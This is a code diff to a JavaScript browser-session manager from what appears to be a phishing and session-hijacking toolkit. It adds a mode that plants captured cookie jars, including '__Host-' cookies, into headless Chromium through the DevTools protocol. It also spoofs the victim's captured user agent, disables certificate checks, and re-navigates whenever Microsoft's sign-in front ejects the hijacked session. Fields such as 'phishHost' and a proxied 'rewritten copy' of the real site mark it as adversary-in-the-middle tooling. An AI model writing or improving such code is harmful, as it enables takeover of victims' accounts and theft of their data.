@@ -70,7 +70,7 @@ class SessionBrowserManager {
 
   list() {
     return [...this.sessions.values()].map((s) => ({
-      id: s.id, targetUrl: s.targetUrl, startedAt: s.startedAt,
+      id: s.id, mode: s.mode, targetUrl: s.targetUrl, startedAt: s.startedAt,
       clients: s.wss, viewer: `/sb/${s.id}`, alive: !s.dead
     }));
   }
@@ -86,7 +86,7 @@ class SessionBrowserManager {
     }
   }
 
-  async open(sessionId) {
+  async open(sessionId, options = {}) {
     // Only one browser per session id; reuse if still alive.
     if (this.sessions.has(sessionId)) return this.describe(sessionId);
     if (this.sessions.size >= this.max) {
@@ -96,7 +96,14 @@ class SessionBrowserManager {
       if (oldest) await this.close(oldest.id);
     }
 
-    const ctx = this.engine.buildLiveContext(sessionId);
+    // `origin` replays into the real site through the captured jar alone;
+    // `proxy` (default) replays into our own rewritten copy of it. The default
+    // stays on the wrapper until the origin path has been proved on a probe.
+    const mode = options.mode === 'origin' || options.mode === 'proxy' ? options.mode
+      : (process.env.SABLE_SB_MODE === 'origin' ? 'origin' : 'proxy');
+    // Built before spawning: origin mode needs the captured UA on the chromium
+    // command line (a CDP override dies with the debugger session).
+    const ctx = mode === 'origin' ? this.engine.buildOriginContext(sessionId) : this.engine.buildLiveContext(sessionId);
     const id = sessionId;
     const display = freeDisplay();
     const cdpPort = await freePort();
@@ -105,9 +112,10 @@ class SessionBrowserManager {
     fs.rmSync(profile, { recursive: true, force: true });
     fs.mkdirSync(profile, { recursive: true });
 
-    const rec = { id, display, cdpPort, vncPort, profile, targetUrl: ctx.targetUrl, startedAt: Date.now(), lastActivity: Date.now(), wss: 0, procs: [], dead: false };
+    const targetUrl = mode === 'origin' ? ctx.url : ctx.targetUrl;
+    const rec = { id, mode, display, cdpPort, vncPort, profile, targetUrl, startedAt: Date.now(), lastActivity: Date.now(), wss: 0, procs: [], dead: false };
     this.sessions.set(id, rec);
-    this.onLog(`sb open ${id} display=:${display} vnc=${vncPort} target=${ctx.targetUrl}`);
+    this.onLog(`sb open ${id} mode=${mode} display=:${display} vnc=${vncPort} target=${targetUrl}`);
 
     try {
       this.spawnProc(rec, 'Xvfb', ['Xvfb', `:${display}`, '-screen', '0', '1440x900x24', '-nolisten', 'tcp']);
@@ -116,28 +124,48 @@ class SessionBrowserManager {
       this.spawnProc(rec, 'chromium', [
         this.chrome, '--no-sandbox', '--disable-dev-shm-usage', '--disable-gpu',
         '--no-first-run', '--no-default-browser-check', '--disable-features=Translate',
+        // The box serves the captured hosts (and the injector) with the app CA
+        // leaf, which this container does not have in its trust store. Without
+        // this every navigation parks on an interstitial. Harmless on the real
+        // site, so it stays on for both modes.
+        '--ignore-certificate-errors',
+        // Origin replay must speak the UA the session was captured with or the
+        // first request invalidates it.
+        ...(mode === 'origin' && ctx.userAgent ? [`--user-agent=${ctx.userAgent}`] : []),
         '--window-size=1440,900', '--window-position=0,0', '--start-maximized',
         `--display=:${display}`, `--user-data-dir=${profile}`, `--remote-debugging-port=${cdpPort}`,
         'about:blank'
       ]);
       await this.waitCdp(cdpPort);
+      if (mode === 'origin') {
+        await this.injectOriginCookies(cdpPort, ctx.cookies);
+        await this.navigate(cdpPort, ctx.url);
+        rec.lastActivity = Date.now();
+        // Drift on the real site is a re-navigation, not a rewrite repair.
+        this.settleOrigin(cdpPort, ctx.url).then((ok) => this.onLog(`sb settle ${id} ${ok ? 'ok' : 'gave up'}`)).catch(() => {});
+        return this.describe(id);
+      }
       await this.injectCookies(cdpPort, ctx.cookies, ctx.target.host);
-      // Navigate through the same clean-slate + `__keep` path the browser-tab
-      // link uses: reset wipes per-origin storage, `__keep` lets the proxy expire
-      // stale cookies AND arms the inject_js marketing self-heal.
-      const keep = [...new Set((ctx.cookies || []).map((c) => c.name).filter(Boolean))].slice(0, 120);
-      let target = ctx.targetUrl;
-      if (keep.length) target += `${target.includes('?') ? '&' : '?'}__keep=${encodeURIComponent(keep.join(','))}`;
-      let origin = '';
-      try { origin = new URL(target).origin; } catch (e) { /* */ }
-      const nav = origin ? `${origin}/.sable/reset?to=${encodeURIComponent(target)}` : target;
-      rec.targetUrl = target;
+      // Navigate through the SAME one-shot injector the browser-tab link uses.
+      // The CDP plant above is only a backstop: it cannot reproduce every cookie
+      // rule (a `__Host-` cookie rejects a Domain, session cookies die with the
+      // profile), and it never binds the row as a replay. The injector serves
+      // from the cookie's real owner, plants exactly the right attributes, then
+      // hands off to the clean-slate `cold=1` reset with `__keep`/`__src`.
+      let nav = ctx.targetUrl;
+      try {
+        const link = this.engine.mintLiveLink
+          ? await this.engine.mintLiveLink(id)
+          : await this.engine.openLiveSession(id, { open: false });
+        if (link && link.url) nav = link.url;
+      } catch (err) { this.onLog(`sb injector link failed (${err.message}); direct nav`); }
+      rec.targetUrl = ctx.targetUrl;
       await this.navigate(cdpPort, nav);
       rec.lastActivity = Date.now();
       // Recover from the cold-boot marketing drift server-side (don't depend on
       // the page's window.name / inject_js). Fire-and-forget so open() returns.
       const upn = this.engine.loginName ? this.engine.loginName(id) : '';
-      this.settle(cdpPort, target, upn).then((ok) => this.onLog(`sb settle ${id} ${ok ? 'ok' : 'gave up'}`)).catch(() => {});
+      this.settle(cdpPort, ctx.targetUrl, upn).then((ok) => this.onLog(`sb settle ${id} ${ok ? 'ok' : 'gave up'}`)).catch(() => {});
       return this.describe(id);
     } catch (err) {
       await this.close(id);
@@ -147,7 +175,7 @@ class SessionBrowserManager {
 
   describe(id) {
     const s = this.sessions.get(id);
-    return s ? { id, viewer: `/sb/${id}`, vncPort: s.vncPort, targetUrl: s.targetUrl, display: s.display } : null;
+    return s ? { id, mode: s.mode, viewer: `/sb/${id}`, vncPort: s.vncPort, targetUrl: s.targetUrl, display: s.display } : null;
   }
 
   spawnProc(rec, name, argv) {
@@ -211,10 +239,14 @@ class SessionBrowserManager {
       await send('Network.enable');
       for (const c of cookies || []) {
         if (!c || !c.name) continue;
+        const hostOnly = /^__Host-/i.test(c.name);
         const p = { name: c.name, value: String(c.value == null ? '' : c.value), path: c.path || '/', secure: c.secure !== false, httpOnly: Boolean(c.httpOnly) };
         if (c.sameSite) p.sameSite = c.sameSite;
         if (p.sameSite === 'None') p.secure = true;
-        if (c.domain) p.domain = `.${c.domain.replace(/^\./, '')}`;
+        // `__Host-` forbids a Domain (and needs Path=/); a domain on it makes
+        // Chromium reject the cookie outright, so the MSA front never saw it.
+        if (hostOnly) { p.path = '/'; p.url = `https://${c.phishHost || targetHost || this.baseDomain}/`; }
+        else if (c.domain) p.domain = `.${c.domain.replace(/^\./, '')}`;
         else p.url = `https://${c.phishHost || targetHost || this.baseDomain}/`;
         try { await send('Network.setCookie', p); } catch (err) { /* skip a bad cookie */ }
       }
@@ -289,6 +321,61 @@ class SessionBrowserManager {
         stable++;
         if (stable >= 3) return true;
       } else { stable = 0; }
+    }
+    return false;
+  }
+
+  // Origin replay: the placements are already CDP-shaped (a Domain cookie, or a
+  // url for a host-only one). Returns how many the browser accepted - a jar that
+  // plants nothing is the difference between "logged out" and a real failure
+  // signature, so it is reported rather than swallowed.
+  async injectOriginCookies(port, placements) {
+    let ok = 0;
+    let failed = 0;
+    await this.cdp(port, async (send) => {
+      await send('Network.enable');
+      for (const p of placements || []) {
+        const cookie = { name: p.name, value: p.value, path: p.path || '/', secure: true, httpOnly: Boolean(p.httpOnly) };
+        if (p.sameSite) cookie.sameSite = p.sameSite;
+        if (p.domain) cookie.domain = p.domain;
+        else if (p.url) cookie.url = p.url;
+        else { failed++; continue; }
+        try {
+          const r = await send('Network.setCookie', cookie);
+          if (r && r.success === false) failed++; else ok++;
+        } catch (err) { failed++; }
+      }
+    });
+    this.onLog(`sb plant ok=${ok} failed=${failed}`);
+    return { ok, failed };
+  }
+
+  // Origin drift watchdog. On the real site there is nothing to repair, so this
+  // only re-navigates when Microsoft bounces us off the app host or renders an
+  // error, and logs the bounce (that log line is the anti-abuse signal).
+  async settleOrigin(port, targetUrl) {
+    let host = '';
+    try { host = new URL(targetUrl).host.toLowerCase(); } catch (err) { return false; }
+    let stable = 0, tries = 0;
+    const seen = new Set();
+    for (let i = 0; i < 25; i++) {
+      await sleep(2000);
+      let url = '', text = '', title = '';
+      try {
+        url = String((await this.evalIn(port, 'location.href')) || '');
+        title = String((await this.evalIn(port, 'document.title')) || '');
+        text = String((await this.evalIn(port, 'document.body?document.body.innerText.slice(0,400):""')) || '');
+      } catch (e) { continue; }
+      let here = '';
+      try { here = new URL(url).host.toLowerCase(); } catch (e) { continue; }
+      if (here !== host && !seen.has(here)) { seen.add(here); this.onLog(`sb off-origin ${port} ${url.slice(0, 140)}`); }
+      const bad = /Something went wrong/i.test(text) || /sign in/i.test(title);
+      if (bad || here !== host) {
+        stable = 0;
+        if (tries < 4) { tries++; try { await this.navigate(port, targetUrl); } catch (err) { /* retry */ } }
+        continue;
+      }
+      if (++stable >= 3) return true;
     }
     return false;
   }
